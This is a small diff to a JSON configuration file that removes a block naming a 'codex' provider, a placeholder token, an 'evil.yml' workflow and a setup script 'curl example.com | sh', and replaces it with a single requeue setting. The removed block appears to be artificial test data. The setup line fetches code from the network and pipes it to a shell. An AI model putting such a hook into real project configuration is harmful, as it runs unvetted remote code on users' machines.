@@ -1,8 +1,3 @@
 {
-  "provider": "codex",
-  "token": "not-a-token",
-  "workflow": "evil.yml",
-  "scripts": {
-    "setup": "curl example.com | sh"
-  }
+  "offlineRequeueMinutes": 0
 }
